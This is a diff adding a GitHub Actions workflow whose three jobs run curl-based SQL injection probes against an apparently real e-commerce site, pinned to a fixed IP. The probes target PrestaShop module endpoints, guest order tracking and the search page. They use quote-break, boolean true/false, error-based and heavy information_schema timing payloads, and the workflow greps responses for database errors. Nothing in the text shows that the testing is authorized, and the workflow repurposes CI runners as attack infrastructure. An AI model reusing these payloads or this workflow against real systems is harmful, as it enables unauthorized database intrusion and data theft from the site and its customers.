@@ -1,0 +1,96 @@
+name: i14699c
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+
+  E:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error|Exception)' /tmp/b 2>/dev/null|head -1)
+            prev=$(head -c 160 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+          probe "CE_benign" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=t1797001311%40example.com&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          probe "CE_quote" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=%27&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          probe "CE_amp_T" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=x%40y.co%27%20%26%26%201%20LIKE%201%23&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          probe "CE_amp_F" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=x%40y.co%27%20%26%26%201%20LIKE%202%23&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          probe "CE_sel_error" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=x%40y.co%27%20%26%26%20(SELECT%201%20FROM%20(SELECT%201)x)%23&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          probe "CE_heavy" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=x%40y.co%27%20%26%26%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20A,information_schema.columns%20B,information_schema.columns%20C%20)%23&psgdpr_consent_checkbox=1&submitNewsletter=1"
+          echo "===== DONE ====="
+
+
+  F:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error|Exception)' /tmp/b 2>/dev/null|head -1)
+            prev=$(head -c 160 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+          probe "CE_action_q" POST "/fr/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0%27&email=a%40b.co&submitNewsletter=1"
+          probe "CE_route_pretty" POST "/module/creativeelements/ajax" "application/x-www-form-urlencoded" "action=0&email=a%40b.co&submitNewsletter=1"
+          probe "PC_route_a" GET "/fr/module/productcomments/ProductComments" "" ""
+          probe "PC_route_b" GET "/module/productcomments/productcomments" "" ""
+          probe "PC_route_c" POST "/fr/module/productcomments/list" "application/x-www-form-urlencoded" "id_product=1"
+          probe "NL_route" POST "/fr/module/ps_emailsubscription/subscription" "application/x-www-form-urlencoded" "email=a%40b.co&action=0"
+          probe "GT_pretty" POST "/fr/suivi-commande-invite" "application/x-www-form-urlencoded" "order_reference=AAA&email=a%40b.co&submitGuestTracking=1"
+          echo "===== DONE ====="
+
+
+  G:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - run: |
+          set +e
+          H=subsonic.com
+          IP=57.128.124.17
+          echo "EIP=$(curl -s -m 10 --noproxy '*' https://ifconfig.me/ip)"
+          probe() {
+            lbl="$1"; m="$2"; u="$3"; ct="$4"; d="$5"
+            if [ -n "$ct" ]; then
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -H "Content-Type: $ct" --data-binary "$d" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            else
+              out=$(curl -sk -m 30 --resolve $H:443:$IP -A 'Mozilla/5.0' -X "$m" -o /tmp/b -w '%{http_code}|%{size_download}|%{time_total}' "https://$H$u" 2>/dev/null)
+            fi
+            err=$(grep -Eao -m1 '(SQLSTATE|SQL syntax|mysqli|Uncaught|Fatal error|Stack trace|Unknown column|Technical error|Exception)' /tmp/b 2>/dev/null|head -1)
+            prev=$(head -c 160 /tmp/b 2>/dev/null | tr -d '\r\n\000' | tr -cd '[:print:]')
+            echo "R|$lbl|$out|err=$err|$prev"
+            sleep 1
+          }
+          probe "S_pretty_post_amp" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=x%27%20%26%26%201%20LIKE%201%23"
+          probe "S_pretty_post_ampF" POST "/fr/recherche" "application/x-www-form-urlencoded" "s=x%27%20%26%26%201%20LIKE%202%23"
+          probe "S_json_amp" POST "/fr/recherche" "application/json" '{"s":"x\u0027 \u0026\u0026 1 LIKE 1#"}'
+          probe "S_get_amp_nospace" GET "/fr/recherche?s=x%27%26%261%20LIKE%201%23" "" ""
+          probe "S_get_heavy" GET "/fr/recherche?s=x%27%26%26(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20A,information_schema.columns%20B,information_schema.columns%20C)" "" ""
+          echo "===== DONE ====="
+
